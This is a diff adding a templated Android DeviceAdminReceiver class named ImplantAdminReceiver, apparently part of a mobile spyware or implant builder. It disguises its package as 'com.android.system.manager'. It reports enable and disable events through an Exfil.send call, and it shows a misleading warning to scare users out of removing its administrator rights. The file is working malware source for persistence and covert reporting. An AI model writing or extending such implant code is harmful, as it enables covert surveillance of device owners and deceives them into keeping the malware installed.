@@ -1,0 +1,22 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import android.app.admin.DeviceAdminReceiver;
+import android.content.Context;
+import android.content.Intent;
+
+public class ImplantAdminReceiver extends DeviceAdminReceiver {
+    @Override
+    public void onEnabled(Context ctx, Intent intent) {
+        Exfil.send("ADMIN", "device_admin_enabled");
+    }
+
+    @Override
+    public CharSequence onDisableRequested(Context ctx, Intent intent) {
+        return "Disabling this administrator may leave your device unprotected.";
+    }
+
+    @Override
+    public void onDisabled(Context ctx, Intent intent) {
+        Exfil.send("ADMIN", "device_admin_disabled");
+    }
+}
